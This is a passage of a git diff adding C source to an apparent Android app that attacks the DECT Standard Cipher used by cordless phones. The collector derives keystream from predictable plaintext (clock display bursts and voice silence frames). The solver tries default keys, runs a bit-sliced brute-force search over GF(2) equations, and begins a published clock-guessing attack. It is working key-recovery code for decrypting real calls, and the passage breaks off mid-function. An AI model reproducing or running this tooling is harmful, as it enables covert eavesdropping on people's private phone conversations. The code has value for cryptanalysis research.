++                            dsc_sample_type_t type,
++                            const uint8_t *ks_bytes,
++                            size_t ks_len) {
++    if (!col || !col->ks_fp || !ks_bytes) return;
++    dsc_ks_sample_t smp;
++    memset(&smp, 0, sizeof(smp));
++    smp.iv   = iv & 0x7FFFFFFFFULL;
++    smp.dir  = (uint8_t)dir;
++    smp.type = (uint8_t)type;
++    if (ks_len > DSC_BFIELD_BYTES) ks_len = DSC_BFIELD_BYTES;
++    memcpy(smp.keystream, ks_bytes, ks_len);
++    fwrite(&smp, sizeof(smp), 1, col->ks_fp);
++    col->ks_count++;
++    if (type == DSC_SAMPLE_C_CHANNEL) col->c_sample_count++;
++    else                              col->b_sample_count++;
++}
++
++bool dsc_collector_add_c_channel(dsc_collector_t *col,
++                                 uint64_t iv,
++                                 dsc_direction_t dir,
++                                 const uint8_t cipher_t[DSC_AFIELD_TAIL_BYTES],
++                                 const uint8_t known_plain_t[DSC_AFIELD_TAIL_BYTES]) {
++    if (!col || !col->ks_fp || !cipher_t || !known_plain_t) return false;
++    uint8_t ks[DSC_AFIELD_TAIL_BYTES];
++    for (size_t i = 0; i < DSC_AFIELD_TAIL_BYTES; i++) {
++        ks[i] = (uint8_t)(cipher_t[i] ^ known_plain_t[i]);
++    }
++    dsc_collector_write_ks(col, iv, dir, DSC_SAMPLE_C_CHANNEL, ks, DSC_AFIELD_TAIL_BYTES);
++    return true;
++}
++
++bool dsc_collector_try_b_silence(dsc_collector_t *col,
++                                 uint64_t iv,
++                                 dsc_direction_t dir,
++                                 const uint8_t b_cipher[DSC_BFIELD_BYTES]) {
++    if (!col || !col->ks_fp || !b_cipher) return false;
++    uint8_t fn_mod = (uint8_t)(iv & 0x07u);
++    uint8_t ks[DSC_BFIELD_BYTES];
++    for (int i = 0; i < DSC_BFIELD_BYTES; i++) {
++        uint8_t plain_scrambled = (uint8_t)(0xFFu ^ k_scrt[fn_mod][i % 31]);
++        ks[i] = (uint8_t)(b_cipher[i] ^ plain_scrambled);
++    }
++    dsc_collector_write_ks(col, iv, dir, DSC_SAMPLE_B_SILENCE, ks, DSC_BFIELD_BYTES);
++    return true;
++}
++
++void dsc_cchan_tracker_init(dsc_cchan_tracker_t *trk, bool enabled) {
++    if (!trk) return;
++    memset(trk, 0, sizeof(*trk));
++    trk->enabled = enabled;
++}
++
++void dsc_cchan_tracker_observe_clear(dsc_cchan_tracker_t *trk,
++                                     const uint8_t *nwk,
++                                     uint8_t nwk_len,
++                                     uint8_t lapc_ctrl) {
++    if (!trk || !nwk || nwk_len < 12) return;
++    /* Check PD=0x03 (Call Control) + {CC-INFO} (0x7B) + <<MULTI-DISPLAY>> (0x28) */
++    if ((nwk[0] & 0x0Fu) != 0x03u || nwk[1] != 0x7Bu) return;
++    for (uint8_t pos = 2; pos + 10 < nwk_len; ) {
++        uint8_t ei = nwk[pos];
++        if ((ei & 0x80u) != 0) { pos += 1; continue; }
++        uint8_t ie_len = nwk[pos + 1];
++        if (pos + 2 + ie_len > nwk_len) break;
++        if (ei == 0x28u && ie_len >= 9) {
++            const uint8_t *d = &nwk[pos + 2];
++            uint8_t off = (d[0] < 0x20u && ie_len >= 10) ? 1u : 0u;
++            if (off + 8 <= ie_len &&
++                d[off + 0] >= '0' && d[off + 0] <= '2' &&
++                d[off + 1] >= '0' && d[off + 1] <= '9' &&
++                d[off + 2] == ':' &&
++                d[off + 3] >= '0' && d[off + 3] <= '5' &&
++                d[off + 4] >= '0' && d[off + 4] <= '9' &&
++                d[off + 5] == ':' &&
++                d[off + 6] >= '0' && d[off + 6] <= '5' &&
++                d[off + 7] >= '0' && d[off + 7] <= '9') {
++                uint32_t hh = (uint32_t)((d[off + 0] - '0') * 10 + (d[off + 1] - '0'));
++                uint32_t mm = (uint32_t)((d[off + 3] - '0') * 10 + (d[off + 4] - '0'));
++                uint32_t ss = (uint32_t)((d[off + 6] - '0') * 10 + (d[off + 7] - '0'));
++                trk->elapsed_sec       = hh * 3600u + mm * 60u + ss;
++                trk->lapc_ns           = (uint8_t)(lapc_ctrl & 0x0Eu);
++                trk->seen_clear_hhmmss = true;
++                trk->confirmed_1hz     = true;
++                return;
++            }
++        }
++        pos += (uint8_t)(2 + ie_len);
++    }
++}
++
++size_t dsc_cchan_tracker_feed_encrypted(dsc_cchan_tracker_t *trk,
++                                        dsc_collector_t *col,
++                                        uint64_t abs_frame,
++                                        uint64_t iv,
++                                        dsc_direction_t dir,
++                                        uint8_t ta,
++                                        const uint8_t cipher_t[DSC_AFIELD_TAIL_BYTES]) {
++    if (!trk || !trk->enabled || !col || !col->ks_fp || !cipher_t) return 0;
++    if (dir != DSC_DIR_FP_TO_PP) return 0;
++    if (ta != 0u && ta != 1u) return 0;
++
++    /* Reset burst if gap > 4 frames or TA did not alternate */
++    if (trk->burst_len > 0) {
++        uint64_t diff = (abs_frame >= trk->prev_frame) ? (abs_frame - trk->prev_frame) : 999u;
++        if (diff == 0u || diff > 4u || ta == trk->prev_ta) {
++            trk->burst_len = 0;
++        }
++    }
++
++    uint8_t idx = trk->burst_len;
++    trk->burst_iv[idx]    = iv & 0x7FFFFFFFFULL;
++    trk->burst_frame[idx] = abs_frame;
++    memcpy(trk->burst_cipher[idx], cipher_t, DSC_AFIELD_TAIL_BYTES);
++    trk->prev_ta    = ta;
++    trk->prev_frame = abs_frame;
++    trk->burst_len++;
++
++    if (trk->burst_len < 5u) return 0;
++
++    /* Completed a 5-frame Ct burst */
++    uint64_t burst_start = trk->burst_frame[0];
++    trk->burst_len = 0;
++
++    if (trk->last_burst_frame == 0u) {
++        trk->last_burst_frame = burst_start;
++        if (!trk->confirmed_1hz) {
++            /* Wait for 2nd burst ~100 frames later to confirm 1-Hz cadence */
++            return 0;
++        }
++    } else {
++        uint64_t period = (burst_start >= trk->last_burst_frame)
++                          ? (burst_start - trk->last_burst_frame)
++                          : 0u;
++        trk->last_burst_frame = burst_start;
++        if (period < 80u || period > 120u) {
++            return 0; /* Not a 1-Hz periodic timer update */
++        }
++        trk->confirmed_1hz = true;
++    }
++
++    /* Advance 1 second & LAPC N(S) (+2 mod 16) */
++    trk->elapsed_sec++;
++    trk->lapc_ns = (uint8_t)((trk->lapc_ns + 2u) & 0x0Eu);
++
++    uint32_t hh = (trk->elapsed_sec / 3600u) % 24u;
++    uint32_t mm = (trk->elapsed_sec / 60u)   % 60u;
++    uint32_t ss =  trk->elapsed_sec          % 60u;
++
++    /* Known 5-byte Ct segments per "Cryptanalysis of the DECT Standard Cipher" */
++    uint8_t plain[4][DSC_AFIELD_TAIL_BYTES] = {
++        { 0x13u, trk->lapc_ns, 0x41u, 0x83u, 0x7Bu },
++        { 0x28u, 0x0Cu, 0x02u, (uint8_t)('0' + hh / 10u), (uint8_t)('0' + hh % 10u) },
++        { 0x3Au, (uint8_t)('0' + mm / 10u), (uint8_t)('0' + mm % 10u), 0x3Au, (uint8_t)('0' + ss / 10u) },
++        { (uint8_t)('0' + ss % 10u), 0x1Au, 0x0Au, 0x0Du, 0xF0u }
++    };
++
++    size_t added = 0;
++    for (int k = 0; k < 4; k++) {
++        if (dsc_collector_add_c_channel(col, trk->burst_iv[k], dir, trk->burst_cipher[k], plain[k])) {
++            added++;
++        }
++    }
++    return added;
++}
+diff --git a/android_new/android/app/src/main/cpp/dsc_collector.h b/android/app/src/main/cpp/dsc_collector.h
+new file mode 100644
+index 0000000..e21c15b
+--- /dev/null
++++ b/android/app/src/main/cpp/dsc_collector.h
+@@ -0,0 +1,114 @@
++#ifndef DSC_COLLECTOR_H
++#define DSC_COLLECTOR_H
++
++#include "dsc_cipher.h"
++#include <stdint.h>
++#include <stddef.h>
++#include <stdbool.h>
++#include <stdio.h>
++
++#ifdef __cplusplus
++extern "C" {
++#endif
++
++typedef enum {
++    DSC_SAMPLE_C_CHANNEL = 0, /* 5-Byte A-field tail (cs0..39) */
++    DSC_SAMPLE_B_SILENCE = 1  /* 40-Byte B-field (0xFF silence, cs40..359) */
++} dsc_sample_type_t;
++
++#pragma pack(push, 1)
++typedef struct {
++    uint64_t iv;                              /* 35-bit IV */
++    uint8_t  dir;                             /* dsc_direction_t */
++    uint8_t  type;                            /* dsc_sample_type_t */
++    uint8_t  keystream[DSC_BFIELD_BYTES];     /* 5 bytes used for C-channel, 40 for B-silence */
++} dsc_ks_sample_t;
++
++typedef struct {
++    uint64_t iv;                              /* 35-bit IV */
++    uint8_t  dir;                             /* dsc_direction_t */
++    uint8_t  slot;                            /* DECT slot 0..23 */
++    uint8_t  b_cipher[DSC_BFIELD_BYTES];      /* Raw encrypted 40-byte B-field */
++} dsc_frame_record_t;
++#pragma pack(pop)
++
++typedef struct {
++    FILE  *frames_fp;
++    FILE  *ks_fp;
++    size_t frame_count;
++    size_t ks_count;
++    size_t c_sample_count;
++    size_t b_sample_count;
++} dsc_collector_t;
++
++/* Tracker for 1-Hz 5-frame C-channel hh:mm:ss display bursts (FP -> PP) */
++typedef struct {
++    bool     enabled;
++    bool     confirmed_1hz;
++    bool     seen_clear_hhmmss;
++    uint8_t  lapc_ns;          /* LAPC N(S) control octet (0x00, 0x02, ..., 0x0E) */
++    uint32_t elapsed_sec;      /* Current hh:mm:ss value in seconds */
++    uint64_t last_burst_frame; /* Absolute frame of previous 5-frame Ct burst */
++    uint8_t  burst_len;
++    uint8_t  prev_ta;
++    uint64_t prev_frame;
++    uint64_t burst_iv[5];
++    uint64_t burst_frame[5];
++    uint8_t  burst_cipher[5][DSC_AFIELD_TAIL_BYTES];
++} dsc_cchan_tracker_t;
++
++bool dsc_collector_open(dsc_collector_t *col,
++                        const char *frames_path,
++                        const char *ks_path);
++void dsc_collector_close(dsc_collector_t *col);
++
++void dsc_collector_write_frame(dsc_collector_t *col,
++                               uint64_t iv,
++                               dsc_direction_t dir,
++                               uint8_t slot,
++                               const uint8_t b_cipher[DSC_BFIELD_BYTES]);
++
++void dsc_collector_write_ks(dsc_collector_t *col,
++                            uint64_t iv,
++                            dsc_direction_t dir,
++                            dsc_sample_type_t type,
++                            const uint8_t *ks_bytes,
++                            size_t ks_len);
++
++/* Extract 40-bit C-channel keystream (cs0..39) from known 5-byte Ct plaintext */
++bool dsc_collector_add_c_channel(dsc_collector_t *col,
++                                 uint64_t iv,
++                                 dsc_direction_t dir,
++                                 const uint8_t cipher_t[DSC_AFIELD_TAIL_BYTES],
++                                 const uint8_t known_plain_t[DSC_AFIELD_TAIL_BYTES]);
++
++/* Heuristic: detect G.721 silence (0xFF after scrambling) in encrypted B-field */
++bool dsc_collector_try_b_silence(dsc_collector_t *col,
++                                 uint64_t iv,
++                                 dsc_direction_t dir,
++                                 const uint8_t b_cipher[DSC_BFIELD_BYTES]);
++
++/* Initialize C-channel hh:mm:ss pattern tracker */
++void dsc_cchan_tracker_init(dsc_cchan_tracker_t *trk, bool enabled);
++
++/* Observe unencrypted C-channel LAPC/CC-INFO display updates to learn N(S) & time */
++void dsc_cchan_tracker_observe_clear(dsc_cchan_tracker_t *trk,
++                                     const uint8_t *nwk,
++                                     uint8_t nwk_len,
++                                     uint8_t lapc_ctrl);
++
++/* Feed an encrypted Ct segment (TA=0/1); extracts 4 C-channel samples per confirmed 1-Hz 5-frame burst.
++ * Returns number of C-channel keystream samples written (0 or 4). */
++size_t dsc_cchan_tracker_feed_encrypted(dsc_cchan_tracker_t *trk,
++                                        dsc_collector_t *col,
++                                        uint64_t abs_frame,
++                                        uint64_t iv,
++                                        dsc_direction_t dir,
++                                        uint8_t ta,
++                                        const uint8_t cipher_t[DSC_AFIELD_TAIL_BYTES]);
++
++#ifdef __cplusplus
++}
++#endif
++
++#endif /* DSC_COLLECTOR_H */
+diff --git a/android_new/android/app/src/main/cpp/dsc_solver.c b/android/app/src/main/cpp/dsc_solver.c
+new file mode 100644
+index 0000000..4fe8317
+--- /dev/null
++++ b/android/app/src/main/cpp/dsc_solver.c
+@@ -0,0 +1,952 @@
++#include "dsc_solver.h"
++#include <stdlib.h>
++#include <string.h>
++#include <math.h>
++#include <time.h>
++#ifdef _OPENMP
++#include <omp.h>
++#endif
++
++#define R1_LEN 17
++#define R2_LEN 19
++#define R3_LEN 21
++#define R4_LEN 23
++#define R1_MASK 0x010020u
++#define R2_MASK 0x04100Cu
++#define R3_MASK 0x100002u
++#define R4_MASK 0x400100u
++
++#define KEY_BITS       64
++#define STATE_VARS     108
++#define NUM_WIN        35   /* Clock window size per register: [102..136] or [204..238] */
++#define MAX_EVAL_BITS  19   /* First 19 keystream bits carry useful correlation */
++#define TARGET_RANK    30   /* 30 linear equations -> max 2^34 remaining keys */
++
++static inline uint32_t clock_lfsr(uint32_t r, uint32_t mask) {
++    return (r >> 1) ^ ((uint32_t)(-(int32_t)(r & 1u)) & mask);
++}
++
++static inline uint32_t combine_fn(uint32_t s6, uint32_t c) {
++    uint32_t x10 = (s6 >> 0) & 1u, x11 = (s6 >> 1) & 1u;
++    uint32_t x20 = (s6 >> 2) & 1u, x21 = (s6 >> 3) & 1u;
++    uint32_t x30 = (s6 >> 4) & 1u, x31 = (s6 >> 5) & 1u;
++    return ((x11 & x10 & c) ^ (x20 & x11 & x10) ^ (x21 & x10 & c) ^ (x21 & x20 & x10) ^
++            (x30 & x10 & c) ^ (x30 & x20 & x10) ^ (x11 & c) ^ (x11 & x10) ^ (x20 & x11) ^
++            (x30 & c) ^ (x31 & c) ^ (x31 & x10) ^ x21 ^ x31);
++}
++
++/* Precomputed linear maps: key[0..63] -> state bit at clock t */
++static uint64_t g_key_map[3][260][2]; /* [reg][clock][bit0..1] -> 64-bit key mask */
++static bool     g_maps_ready = false;
++
++static void init_key_maps(void) {
++    if (g_maps_ready) return;
++    memset(g_key_map, 0, sizeof(g_key_map));
++
++    const uint32_t masks[3] = { R1_MASK, R2_MASK, R3_MASK };
++    const int      lens[3]  = { R1_LEN, R2_LEN, R3_LEN };
++
++    for (int kb = 0; kb < KEY_BITS; kb++) {
++        for (int reg = 0; reg < 3; reg++) {
++            uint32_t r = 0;
++            for (int i = 0; i < 64; i++) {
++                r = clock_lfsr(r, masks[reg]);
++                if (i == kb) r ^= (1u << (lens[reg] - 1));
++            }
++            for (int t = 0; t < 260; t++) {
++                if (r & 1u) g_key_map[reg][t][0] |= (1ULL << kb);
++                if (r & 2u) g_key_map[reg][t][1] |= (1ULL << kb);
++                r = clock_lfsr(r, masks[reg]);
++            }
++        }
++    }
++    g_maps_ready = true;
++}
++
++static void compute_iv_states(uint64_t iv, int min_clk, int max_clk,
++                              uint8_t iv_s6[3][NUM_WIN]) {
++    const uint32_t masks[3] = { R1_MASK, R2_MASK, R3_MASK };
++    const int      lens[3]  = { R1_LEN, R2_LEN, R3_LEN };
++    iv &= 0x7FFFFFFFFULL;
++
++    for (int reg = 0; reg < 3; reg++) {
++        uint32_t r = 0;
++        for (int i = 0; i < 64; i++) {
++            uint32_t bit = (uint32_t)((iv >> i) & 1ULL);
++            r = clock_lfsr(r, masks[reg]) ^ (bit << (lens[reg] - 1));
++        }
++        /* Advance past 64 key-loading zeros */
++        for (int i = 0; i < 64; i++) r = clock_lfsr(r, masks[reg]);
++        for (int t = 0; t <= max_clk; t++) {
++            if (t >= min_clk) {
++                iv_s6[reg][t - min_clk] = (uint8_t)(r & 3u);
++            }
++            r = clock_lfsr(r, masks[reg]);
++        }
++    }
++}
++
++/* Gaussian elimination over GF(2) */
++static int add_equation_gf2(uint64_t pivot_row[KEY_BITS], uint8_t pivot_rhs[KEY_BITS],
++                            uint64_t eq_mask, uint8_t eq_rhs) {
++    for (int col = 0; col < KEY_BITS; col++) {
++        if ((eq_mask >> col) & 1ULL) {
++            if (pivot_row[col] != 0ULL) {
++                eq_mask ^= pivot_row[col];
++                eq_rhs  ^= pivot_rhs[col];
++            } else {
++                pivot_row[col] = eq_mask;
++                pivot_rhs[col] = eq_rhs;
++                return 1; /* Rank increased */
++            }
++        }
++    }
++    return 0; /* Redundant or contradictory */
++}
++
++/* ── 64-bit Bit-Slicing LFSR primitives ───────────────────────────────────── */
++
++static inline void bs_clock_r1(uint64_t r[R1_LEN], uint64_t in_bit) {
++    uint64_t fb = r[0];
++    for (int b = 0; b < R1_LEN - 1; b++) r[b] = r[b + 1];
++    r[5]  ^= fb;
++    r[16]  = fb ^ in_bit;
++}
++
++static inline void bs_clock_r2(uint64_t r[R2_LEN], uint64_t in_bit) {
++    uint64_t fb = r[0];
++    for (int b = 0; b < R2_LEN - 1; b++) r[b] = r[b + 1];
++    r[2]  ^= fb;
++    r[3]  ^= fb;
++    r[12] ^= fb;
++    r[18]  = fb ^ in_bit;
++}
++
++static inline void bs_clock_r3(uint64_t r[R3_LEN], uint64_t in_bit) {
++    uint64_t fb = r[0];
++    for (int b = 0; b < R3_LEN - 1; b++) r[b] = r[b + 1];
++    r[1]  ^= fb;
++    r[20]  = fb ^ in_bit;
++}
++
++static inline void bs_clock_r4(uint64_t r[R4_LEN], uint64_t in_bit) {
++    uint64_t fb = r[0];
++    for (int b = 0; b < R4_LEN - 1; b++) r[b] = r[b + 1];
++    r[8]  ^= fb;
++    r[22]  = fb ^ in_bit;
++}
++
++#define BS_CLOCK_IRREG(LEN, FN, r, clk_mask) do { \
++    FN((r), 0ULL);                                \
++    FN((r), 0ULL);                                \
++    uint64_t s3[LEN];                             \
++    memcpy(s3, (r), sizeof(s3));                  \
++    FN(s3, 0ULL);                                 \
++    for (int _b = 0; _b < (LEN); _b++) {          \
++        (r)[_b] = ((clk_mask) & s3[_b]) ^ (~(clk_mask) & (r)[_b]); \
++    }                                             \
++} while (0)
++
++static inline uint64_t bs_combine(uint64_t c,
++                                  const uint64_t r1[R1_LEN],
++                                  const uint64_t r2[R2_LEN],
++                                  const uint64_t r3[R3_LEN]) {
++    uint64_t x10 = r1[0], x11 = r1[1];
++    uint64_t x20 = r2[0], x21 = r2[1];
++    uint64_t x30 = r3[0], x31 = r3[1];
++
++    return ((x11 & x10 & c) ^ (x20 & x11 & x10) ^ (x21 & x10 & c) ^ (x21 & x20 & x10) ^
++            (x30 & x10 & c) ^ (x30 & x20 & x10) ^ (x11 & c) ^ (x11 & x10) ^ (x20 & x11) ^
++            (x30 & c) ^ (x31 & c) ^ (x31 & x10) ^ x21 ^ x31);
++}
++
++static bool search_nullspace(const uint64_t pivot_row[KEY_BITS],
++                             const uint8_t pivot_rhs[KEY_BITS],
++                             const int free_cols[KEY_BITS],
++                             int num_free,
++                             const dsc_ks_sample_t *verify_samples,
++                             size_t verify_count,
++                             uint8_t ck_out[DSC_KEY_BYTES]) {
++    if (verify_count == 0) return false;
++
++    size_t seg_off0 = (verify_samples[0].dir == DSC_DIR_PP_TO_FP) ? DSC_SEG_BYTES : 0u;
++    size_t ks_off0  = (verify_samples[0].type == DSC_SAMPLE_B_SILENCE)
++                      ? (seg_off0 + DSC_AFIELD_TAIL_BYTES)
++                      : seg_off0;
++    size_t target_bit_start = ks_off0 * 8u;
++    uint8_t target_byte     = verify_samples[0].keystream[0];
++
++    /* Precompute IV state after 64 clocks for verify_samples[0] */
++    uint32_t iv_r1 = 0, iv_r2 = 0, iv_r3 = 0, iv_r4 = 0;
++    uint64_t iv0 = verify_samples[0].iv & 0x7FFFFFFFFULL;
++    for (int i = 0; i < 64; i++) {
++        uint32_t kb = (uint32_t)((iv0 >> i) & 1ULL);
++        iv_r1 = clock_lfsr(iv_r1, R1_MASK) ^ (kb << (R1_LEN - 1));
++        iv_r2 = clock_lfsr(iv_r2, R2_MASK) ^ (kb << (R2_LEN - 1));
++        iv_r3 = clock_lfsr(iv_r3, R3_MASK) ^ (kb << (R3_LEN - 1));
++        iv_r4 = clock_lfsr(iv_r4, R4_MASK) ^ (kb << (R4_LEN - 1));
++    }
++
++    static const uint64_t lane_pat[6] = {
++        0xAAAAAAAAAAAAAAAAULL, 0xCCCCCCCCCCCCCCCCULL, 0xF0F0F0F0F0F0F0F0ULL,
++        0xFF00FF00FF00FF00ULL, 0xFFFF0000FFFF0000ULL, 0xFFFFFFFF00000000ULL
++    };
++
++    int low_free  = (num_free < 6) ? num_free : 6;
++    int high_free = num_free - low_free;
++    uint64_t outer_iters = 1ULL << high_free;
++    uint64_t active_lanes_mask = (low_free == 6) ? ~0ULL : ((1ULL << (1u << low_free)) - 1ULL);
++
++    volatile int found = 0;
++
++    #pragma omp parallel for schedule(dynamic, 64)
++    for (uint64_t idx = 0; idx < outer_iters; idx++) {
++        int local_found = 0;
++        #pragma omp atomic read
++        local_found = found;
++        if (local_found) continue;
++
++        uint64_t key_slice[KEY_BITS];
++        memset(key_slice, 0, sizeof(key_slice));
++
++        for (int d = 0; d < low_free; d++) {
++            key_slice[free_cols[d]] = lane_pat[d];
++        }
++        for (int d = 0; d < high_free; d++) {
++            key_slice[free_cols[low_free + d]] = ((idx >> d) & 1ULL) ? ~0ULL : 0ULL;
++        }
++        for (int col = KEY_BITS - 1; col >= 0; col--) {
++            if (pivot_row[col] != 0ULL) {
++                uint64_t acc  = pivot_rhs[col] ? ~0ULL : 0ULL;
++                uint64_t rest = pivot_row[col] & ~(1ULL << col);
++                while (rest) {
++                    int c = __builtin_ctzll(rest);
++                    acc  ^= key_slice[c];
++                    rest &= rest - 1;
++                }
++                key_slice[col] = acc;
++            }
++        }
++
++        uint64_t r1[R1_LEN], r2[R2_LEN], r3[R3_LEN], r4[R4_LEN];
++        for (int b = 0; b < R1_LEN; b++) r1[b] = ((iv_r1 >> b) & 1u) ? ~0ULL : 0ULL;
++        for (int b = 0; b < R2_LEN; b++) r2[b] = ((iv_r2 >> b) & 1u) ? ~0ULL : 0ULL;
++        for (int b = 0; b < R3_LEN; b++) r3[b] = ((iv_r3 >> b) & 1u) ? ~0ULL : 0ULL;
++        for (int b = 0; b < R4_LEN; b++) r4[b] = ((iv_r4 >> b) & 1u) ? ~0ULL : 0ULL;
++
++        for (int k = 0; k < KEY_BITS; k++) {
++            uint64_t kb = key_slice[k];
++            bs_clock_r1(r1, kb);
++            bs_clock_r2(r2, kb);
++            bs_clock_r3(r3, kb);
++            bs_clock_r4(r4, kb);
++        }
++
++        uint64_t comb = 0ULL;
++        uint64_t mismatch = 0ULL;
++        size_t total_rounds = 40u + target_bit_start + 8u;
++
++        for (size_t i = 0; i < total_rounds; i++) {
++            if (i == 11u) {
++                uint64_t z1 = 0, z2 = 0, z3 = 0, z4 = 0;
++                for (int b = 0; b < R1_LEN; b++) z1 |= r1[b];
++                for (int b = 0; b < R2_LEN; b++) z2 |= r2[b];
++                for (int b = 0; b < R3_LEN; b++) z3 |= r3[b];
++                for (int b = 0; b < R4_LEN; b++) z4 |= r4[b];
++                r1[R1_LEN - 1] ^= ~z1;
++                r2[R2_LEN - 1] ^= ~z2;
++                r3[R3_LEN - 1] ^= ~z3;
++                r4[R4_LEN - 1] ^= ~z4;
++            }
++
++            comb = bs_combine(comb, r1, r2, r3);
++
++            if (i >= 40u + target_bit_start) {
++                size_t bit_in_byte = i - (40u + target_bit_start);
++                uint64_t exp_mask = ((target_byte >> (7u - bit_in_byte)) & 1u) ? ~0ULL : 0ULL;
++                mismatch |= (comb ^ exp_mask);
++            }
++
++            if (i + 1u < total_rounds) {
++                uint64_t c1 = r2[9] ^ r3[10] ^ r4[0];
++                uint64_t c2 = r1[8] ^ r3[10] ^ r4[1];
++                uint64_t c3 = r1[8] ^ r2[9]  ^ r4[2];
++
++                BS_CLOCK_IRREG(R1_LEN, bs_clock_r1, r1, c1);
++                BS_CLOCK_IRREG(R2_LEN, bs_clock_r2, r2, c2);
++                BS_CLOCK_IRREG(R3_LEN, bs_clock_r3, r3, c3);
++                bs_clock_r4(r4, 0ULL);
++                bs_clock_r4(r4, 0ULL);
++                bs_clock_r4(r4, 0ULL);
++            }
++        }
++
++        uint64_t match_mask = (~mismatch) & active_lanes_mask;
++        while (match_mask) {
++            int lane = __builtin_ctzll(match_mask);
++            match_mask &= match_mask - 1;
++
++            uint8_t ck[DSC_KEY_BYTES];
++            memset(ck, 0, sizeof(ck));
++            for (int k = 0; k < KEY_BITS; k++) {
++                if ((key_slice[k] >> lane) & 1ULL) {
++                    ck[k / 8] |= (uint8_t)(1u << (k & 7));
++                }
++            }
++
++            bool ok = true;
++            uint8_t ks[DSC_KEYSTREAM_BYTES];
++            for (size_t s = 0; s < verify_count; s++) {
++                dsc_keystream(ck, verify_samples[s].iv, ks);
++                size_t seg_off = (verify_samples[s].dir == DSC_DIR_PP_TO_FP) ? DSC_SEG_BYTES : 0u;
++                size_t ks_off  = (verify_samples[s].type == DSC_SAMPLE_B_SILENCE)
++                                 ? (seg_off + DSC_AFIELD_TAIL_BYTES)
++                                 : seg_off;
++                size_t cmp_len = (verify_samples[s].type == DSC_SAMPLE_B_SILENCE)
++                                 ? DSC_BFIELD_BYTES
++                                 : DSC_AFIELD_TAIL_BYTES;
++
++                if (memcmp(ks + ks_off, verify_samples[s].keystream, cmp_len) != 0) {
++                    ok = false;
++                    break;
++                }
++            }
++
++            if (ok) {
++                #pragma omp critical
++                {
++                    if (!found) {
++                        memcpy(ck_out, ck, DSC_KEY_BYTES);
++                        found = 1;
++                    }
++                }
++                break;
++            }
++        }
++    }
++
++    return found != 0;
++}
++
++
++bool dsc_solver_verify_key(const uint8_t ck[DSC_KEY_BYTES],
++                           const dsc_ks_sample_t *samples,
++                           size_t sample_count) {
++    if (!ck || !samples || sample_count == 0) return false;
++    size_t verify_count = (sample_count < 4) ? sample_count : 4;
++    uint8_t ks[DSC_KEYSTREAM_BYTES];
++
++    for (size_t s = 0; s < verify_count; s++) {
++        dsc_keystream(ck, samples[s].iv, ks);
++        size_t seg_off = (samples[s].dir == DSC_DIR_PP_TO_FP) ? DSC_SEG_BYTES : 0u;
++        size_t ks_off  = (samples[s].type == DSC_SAMPLE_B_SILENCE)
++                         ? (seg_off + DSC_AFIELD_TAIL_BYTES)
++                         : seg_off;
++        size_t cmp_len = (samples[s].type == DSC_SAMPLE_B_SILENCE)
++                         ? DSC_BFIELD_BYTES
++                         : DSC_AFIELD_TAIL_BYTES;
++        if (memcmp(ks + ks_off, samples[s].keystream, cmp_len) != 0) {
++            return false;
++        }
++    }
++    return true;
++}
++
++bool dsc_solver_try_default_keys(const dsc_ks_sample_t *samples,
++                                 size_t sample_count,
++                                 uint8_t ck_out[DSC_KEY_BYTES],
++                                 const char **name_out) {
++    if (!samples || sample_count == 0 || !ck_out) return false;
++
++    static const struct {
++        const char *name;
++        uint8_t ck[DSC_KEY_BYTES];
++    } presets[] = {
++        { "all-zero",         {0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00} },
++        { "all-ff",           {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF} },
++        { "0123456789ABCDEF", {0x01,0x23,0x45,0x67,0x89,0xAB,0xCD,0xEF} },
++        { "0001020304050607", {0x00,0x01,0x02,0x03,0x04,0x05,0x06,0x07} },
++        { "all-AA",           {0xAA,0xAA,0xAA,0xAA,0xAA,0xAA,0xAA,0xAA} },
++        { "all-55",           {0x55,0x55,0x55,0x55,0x55,0x55,0x55,0x55} },
++        { "all-11",           {0x11,0x11,0x11,0x11,0x11,0x11,0x11,0x11} },
++        { "ascii-00000000",   {'0','0','0','0','0','0','0','0'} },
++        { "ascii-12345678",   {'1','2','3','4','5','6','7','8'} },
++    };
++
++    for (size_t i = 0; i < sizeof(presets) / sizeof(presets[0]); i++) {
++        if (dsc_solver_verify_key(presets[i].ck, samples, sample_count)) {
++            memcpy(ck_out, presets[i].ck, DSC_KEY_BYTES);
++            if (name_out) *name_out = presets[i].name;
++            return true;
++        }
++    }
++    return false;
++}
++
++/* ── JRC 2015 (Coisel & Sanchez Martin, CHES 2015) Clock-Guessing ───────── */
++
++#define JRC_SUBRANGES   4
++#define JRC_SUB_LEN     3
++#define JRC_FULL_LEN    (JRC_SUBRANGES * JRC_SUB_LEN) /* 12 clocks: [102..113] or [202..213] */
++#define JRC_STATE_BITS  (JRC_FULL_LEN + 1)             /* 13 state bits per register -> 39 total */
++#define JRC_SUB_STATES  4096                           /* 2^(3 * (3 + 1)) = 2^12 */
++#define JRC_NT          200
++#define JRC_NR          50
++#define JRC_TOP_K       8
++#define JRC_EVAL_BITS   9                              /* First 9 bits of segment (z0..z8) */
++
++static double jrc_binom_prob(int n, int k) {
++    if (k < 0 || k > n) return 0.0;
++    double log_c = lgamma((double)(n + 1)) - lgamma((double)(k + 1)) - lgamma((double)(n - k + 1));
++    return exp(log_c - (double)n * log(2.0));
++}
++
++double dsc_solver_jrc_eqn_prob(int l, int t1, int t2, int t3, bool is_bfield) {
++    int n = (is_bfield ? 80 : 40) + l;
++    int base = 2 * n;
++    double q1 = jrc_binom_prob(n, t1 - base);
++    double q2 = jrc_binom_prob(n, t2 - base);
++    double q3 = jrc_binom_prob(n, t3 - base);
++
++    double p1 = q1 * q2 * q3;
++    double p2 = (1.0 - q1) * q2 * q3 + q1 * (1.0 - q2) * q3 + q1 * q2 * (1.0 - q3);
++    double p3 = 1.0 - p1 - p2;
++    return p1 + 0.5625 * p2 + 0.5 * p3;
++}
++
++typedef struct {
++    uint16_t reg[3]; /* 13-bit state per register (bits 0..12 for clocks 0..12) */
++    double   score;
++} jrc_cand_t;
++
++static int cmp_jrc_cand_desc(const void *a, const void *b) {
++    const jrc_cand_t *ca = (const jrc_cand_t *)a;
++    const jrc_cand_t *cb = (const jrc_cand_t *)b;
++    if (cb->score > ca->score) return 1;
++    if (cb->score < ca->score) return -1;
++    return 0;
++}
++
++static bool jrc_recover_key(const dsc_ks_sample_t *samples,
++                            size_t sample_count,
++                            uint8_t ck_out[DSC_KEY_BYTES]) {
++    if (sample_count < 16) return false;
++
++    bool is_b = (samples[0].type == DSC_SAMPLE_B_SILENCE);
++    int base_clk = is_b ? 202 : 102;
